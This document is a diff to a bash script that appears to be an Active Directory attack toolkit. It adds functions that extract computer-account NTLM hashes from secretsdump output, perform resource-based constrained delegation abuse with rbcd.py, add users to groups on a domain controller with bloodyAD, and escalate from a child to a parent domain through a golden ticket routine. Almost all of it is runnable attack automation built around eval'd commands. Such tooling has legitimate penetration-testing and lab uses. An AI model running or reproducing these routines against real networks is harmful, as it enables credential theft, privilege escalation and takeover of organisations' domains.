@@ -165,14 +165,29 @@ perform_gpo_abuse_linux() {
     popd || exit 1
 }
 
+get_controlled_computer_hash() {
+    
+    run_impacket_secretsdump
+    if [[ -z "$controlled_computer_name" ]]; then
+        echo "Controlled computer name must be set before getting its hash."
+        return 1
+    fi
+    local escaped_controlled_computer_name=$(echo "$controlled_computer_name" | sed 's/\$/\\\$/')
+    ntlm_hash=$(cat $hash_file.secrets | grep "$escaped_controlled_computer_name" | tail -n 1 | awk -F: '{print $3}')
+    echo "NTLM hash for $controlled_computer_name: $ntlm_hash"
+    controlled_computer_hash=$ntlm_hash
+    rbcd_ntlm_hash=$ntlm_hash
+    rbcd_username=$controlled_computer_name
+}
+
 perform_rbcd_linux() {
     download_powerview
     echo "Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {\$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID \$_.SecurityIdentifier.value) -Force; \$_} | Where-Object { \$_.ActiveDirectoryRights -like '*GenericWrite*' }"
     if [[ -z "$controlled_computer_name" ]]; then
         echo "Assuming you don't have a controlled computer name"
     fi
-    if [[ -z "$controlled_computer_pass" ]]; then
-        echo "Assuming you don't have a controlled computer password"
+    if [[ -z "$controlled_computer_pass" ]] && [[ -z "$controlled_computer_hash" ]]; then
+        echo "Assuming you don't have a controlled computer password or hash"
     fi
     if [[ -z "$domain_fqdn" ]] || [[ -z "$rbcd_username" ]]; then
         echo "Domain FQDN, rbcd_username, password must be set before running RBCD."
@@ -202,7 +217,7 @@ perform_rbcd_linux() {
         credentials="$credentials -hashes :$rbcd_ntlm_hash"
     fi
     local command=""
-    if [[ ! -z "$controlled_computer_name" ]] && [[ ! -z "$controlled_computer_pass" ]]; then
+    if [[ ! -z "$controlled_computer_name" ]] && [[ ! -z "$controlled_computer_pass"  || ! -z "$controlled_computer_hash" ]]; then
         echo "Using controlled computer name: $controlled_computer_name"
     else
         controlled_computer_name='ATTACKERSYSTEM$'
@@ -218,7 +233,11 @@ perform_rbcd_linux() {
         target_spn=cifs/$target_computer.$domain_fqdn
         echo "Using default target SPN: $target_spn"
     fi
-    # rbcd.py -delegate-from "$controlled_computer_name" -delegate-to "$target_computer\$" -dc-ip "$dc_ip" -action 'write' $credentials
+    echo "Reading the attribute"
+    command="rbcd.py -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'read' $credentials"
+    echo "Running command: $command"
+    eval "$command"
+    echo "Appending value to the msds-allowedtoactonbehalfofotheridentity attribute"
     command="rbcd.py -delegate-from \"$controlled_computer_name\" -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'write' $credentials"
     echo "Running command: $command"
     eval "$command"
@@ -863,4 +882,67 @@ perform_impersonating_authentication_token() {
         create_powershell_interactive_shell_memory
     fi
     echo ".\PsExec.exe -accepteula -i $target_session '$cmd'"
+}
+
+download_bloody_ad() {
+    local url="https://github.com/CravateRouge/bloodyAD/archive/refs/heads/main.zip"
+    bloody_dir="bloodyAD"
+    download_git_mainzip $url "$bloody_dir"
+}
+
+perform_bloody_ad_addmember() {
+    download_bloody_ad
+    if [[ -z $username ]] || [[ -z $domain ]]; then
+        echo "Username not set or domain not set"
+        return 1
+    fi
+    if [[ -z $dc_ip ]]; then
+        echo "DC IP not set"
+        return 1
+    fi
+    if [[ -z $target_group ]] || [[ -z $target_user ]]; then
+        echo "Target group or target user not set"
+        return 1
+    fi
+    pushd $bloody_dir || return 1
+    local command="./bloodyAD.py --host $dc_ip -d $domain -u \"$username\" -p \"$password\" add groupMember \"$target_group\" \"$target_user\""
+    echo "$command"
+    eval "$command"
+    popd || return 1
+}
+
+perform_child_to_parent_trust() {
+    if [[ -z $username ]] || [[ -z $domain ]] ; then
+        echo "Username, domain not set"
+        return 1
+    fi
+    if [[ -z $password ]] && [[ -z $ntlm_hash ]]; then
+        echo "Password or NTLM hash not set"
+        return 1
+    fi   
+    if [[ -z $target_dc ]]; then
+        echo "Target DC not set"
+        return 1
+    fi
+    if [[ -z $target_domain_fqdn ]]; then
+        echo "Target domain FQDN not set"
+        return 1
+    fi
+    if [[ -z $target_trusted_account ]]; then
+        echo "Target trusted account not set. Trusted account is usually the domain name minus com, exxample, corp1.com, so corp1\$"
+        return 1
+    fi
+    if [[ -z $target_username ]]; then
+        target_username=administrator
+        echo "Target username not set, using default: $target_username"
+    fi
+    echo "Performing child to parent trust with the following parameters:"
+    echo "Username: $username"
+    echo "Domain: $domain"
+    echo "Target DC: $target_dc"
+    echo "Target Domain FQDN: $target_domain_fqdn"
+    echo "Target Trusted Account: $target_trusted_account"
+    echo "Target Username: $target_username"
+    perform_golden_ticket
+
 }
